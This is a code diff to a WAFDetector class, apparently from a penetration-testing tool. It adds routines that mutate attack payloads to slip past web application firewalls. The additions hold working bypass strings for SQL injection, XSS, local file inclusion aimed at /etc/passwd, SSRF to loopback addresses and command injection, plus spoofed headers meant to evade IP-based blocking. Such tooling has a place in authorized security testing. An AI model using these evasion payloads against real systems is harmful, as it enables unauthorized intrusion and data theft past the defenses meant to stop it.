@@ -356,34 +356,104 @@ class WAFDetector:
             variants.append(payload.replace("'", "%2527"))
             # Concat bypass
             variants.append(payload.replace("UNION SELECT", "UNION/**/SELECT"))
+            # Inline comment between keywords
+            variants.append(payload.replace("UNION", "UN/*!*/ION").replace("SELECT", "SE/*!*/LECT"))
+            # Tab/newline whitespace substitution
+            variants.append(payload.replace(" ", "\t"))
+            variants.append(payload.replace(" ", "%0a"))
             if self.status.evasion_mode == "ultra-stealth":
                 # Hex encoding
                 variants.append(payload.replace("'", "0x27"))
                 # Scientific notation for numbers  
                 variants.append(payload.replace("1", "1e0"))
+                # MySQL version comment bypass
+                variants.append(payload.replace("UNION", "/*!50000UNION*/"))
+                # Null byte insertion
+                variants.append(payload.replace(" ", "%00 "))
         
         elif attack_type == "xss":
             # Case variation
             variants.append(payload.replace("<script>", "<ScRiPt>"))
-            # Event handler alternative 
-            if "<script>" in payload:
+            # Event handler alternatives
+            if "<script>" in payload.lower():
                 variants.append('<img src=x onerror=alert(1)>')
                 variants.append('<svg/onload=alert(1)>')
-            # HTML entity encoding
-            variants.append(payload.replace("<", "&lt;").replace(">", "&gt;"))
-            if self.status.evasion_mode == "ultra-stealth":
                 variants.append('<details/open/ontoggle=alert(1)>')
+                variants.append('<body/onload=alert(1)>')
+            # Double encoding
+            variants.append(payload.replace("<", "%253C").replace(">", "%253E"))
+            # JavaScript protocol
+            variants.append('javascript:alert(1)//')
+            if self.status.evasion_mode == "ultra-stealth":
                 variants.append('"><img src=x onerror=alert(1)>')
+                variants.append('<math><mtext><table><mglyph><svg><mtext><textarea><path id=x d=""><animate attributeName=d dur=1s to="M0 0"/></textarea></mtext></svg></mglyph></table></mtext></math>')
+                variants.append("<svg><animate onbegin=alert(1) attributeName=x dur=1s>")
+                # Backtick substitution (CloudFlare bypass)
+                variants.append(payload.replace("(", "`").replace(")", "`"))
         
         elif attack_type == "lfi":
             # Double encoding
             variants.append(payload.replace("../", "..%252f"))
             # Null byte
             variants.append(payload + "%00")
-            # UTF-8 encoding
+            # UTF-8 overlong encoding
             variants.append(payload.replace("../", "..%c0%af"))
-        
-        return variants
+            # Dot variations
+            variants.append(payload.replace("../", "....//"))
+            variants.append(payload.replace("../", "..%2f"))
+            if self.status.evasion_mode == "ultra-stealth":
+                # Path normalization bypass
+                variants.append(payload.replace("../", "..\\/"))
+                variants.append(payload.replace("/etc/passwd", "/etc/./passwd"))
+
+        elif attack_type == "ssrf":
+            # IP obfuscation variants
+            variants.append(payload.replace("127.0.0.1", "0x7f000001"))
+            variants.append(payload.replace("127.0.0.1", "2130706433"))
+            variants.append(payload.replace("127.0.0.1", "0177.0.0.1"))
+            variants.append(payload.replace("localhost", "127.0.0.1"))
+            if self.status.evasion_mode == "ultra-stealth":
+                variants.append(payload.replace("127.0.0.1", "[::1]"))
+                variants.append(payload.replace("http://", "http://127.0.0.1@"))
+
+        elif attack_type == "rce":
+            # Command separator alternatives
+            variants.append(payload.replace(";", "%0a"))
+            variants.append(payload.replace(";", "\n"))
+            variants.append(payload.replace(" ", "${IFS}"))
+            if self.status.evasion_mode == "ultra-stealth":
+                variants.append(payload.replace(" ", "$IFS$9"))
+                # Wildcard bypass: /etc/passwd → /e??/p???wd
+                variants.append(payload.replace("/bin/", "/b?n/"))
+
+        # Deduplicate while preserving order
+        seen = set()
+        unique = []
+        for v in variants:
+            if v not in seen:
+                seen.add(v)
+                unique.append(v)
+        return unique
+
+    def get_evasion_headers(self) -> dict[str, str]:
+        """Get HTTP headers that help bypass WAF IP-based blocking."""
+        if self.status.evasion_mode == "normal":
+            return {}
+        headers = {
+            "X-Originating-IP": "127.0.0.1",
+            "X-Forwarded-For": "127.0.0.1",
+            "X-Remote-IP": "127.0.0.1",
+            "X-Remote-Addr": "127.0.0.1",
+        }
+        if self.status.evasion_mode == "ultra-stealth":
+            headers.update({
+                "X-Original-URL": "/",
+                "X-Rewrite-URL": "/",
+                "X-Custom-IP-Authorization": "127.0.0.1",
+                "X-Forwarded-Host": "localhost",
+                "Content-Type": "application/x-www-form-urlencoded; charset=ibm500",
+            })
+        return headers
 
     def should_retry_with_evasion(self, output: str) -> bool:
         """Check if the output suggests WAF blocking that might benefit from evasion retry."""
